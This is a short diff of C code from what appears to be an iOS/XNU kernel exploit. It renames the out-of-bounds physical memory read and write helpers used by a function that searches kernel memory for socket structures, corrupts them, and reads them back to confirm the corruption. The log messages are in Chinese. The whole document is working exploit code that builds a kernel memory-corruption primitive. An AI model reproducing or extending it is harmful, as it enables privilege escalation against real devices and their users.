@@ -104,7 +104,7 @@ void sockets_release(void) {
 kern_return_t find_and_corrupt_socket(mach_port_t memory_object, mach_vm_offset_t seeking_offset, uint8_t* read_buffer, uint8_t* write_buffer, uint64_t target_inp_gencnt_list[MAX_SOCKETS_COUNT],
                                       size_t* target_inp_gencnt_count, bool do_read) {
     if (do_read) {
-        if (physical_oob_read_mo_with_retry(memory_object, seeking_offset, g_ctx.oob_size, g_ctx.oob_offset, read_buffer) != KERN_SUCCESS) {
+        if (cs_read_retry(memory_object, seeking_offset, g_ctx.oob_size, g_ctx.oob_offset, read_buffer) != KERN_SUCCESS) {
             return KERN_FAILURE;
         }
     }
@@ -248,12 +248,12 @@ kern_return_t find_and_corrupt_socket(mach_port_t memory_object, mach_vm_offset_
         }
 
         // write
-        if (physical_oob_write_mo(memory_object, seeking_offset, g_ctx.oob_size, g_ctx.oob_offset, write_buffer) != KERN_SUCCESS) {
+        if (cs_write(memory_object, seeking_offset, g_ctx.oob_size, g_ctx.oob_offset, write_buffer) != KERN_SUCCESS) {
             LOG_ERR("corrupt: 第 %d 次写失败，放弃本页", corrupt_try);
             break;
         }
         // read info back to check if we really corrupted
-        if (physical_oob_read_mo_with_retry(memory_object, seeking_offset, g_ctx.oob_size, g_ctx.oob_offset, read_buffer) != KERN_SUCCESS) {
+        if (cs_read_retry(memory_object, seeking_offset, g_ctx.oob_size, g_ctx.oob_offset, read_buffer) != KERN_SUCCESS) {
             LOG_ERR("corrupt: 第 %d 次读回失败，放弃本页", corrupt_try);
             break;
         }
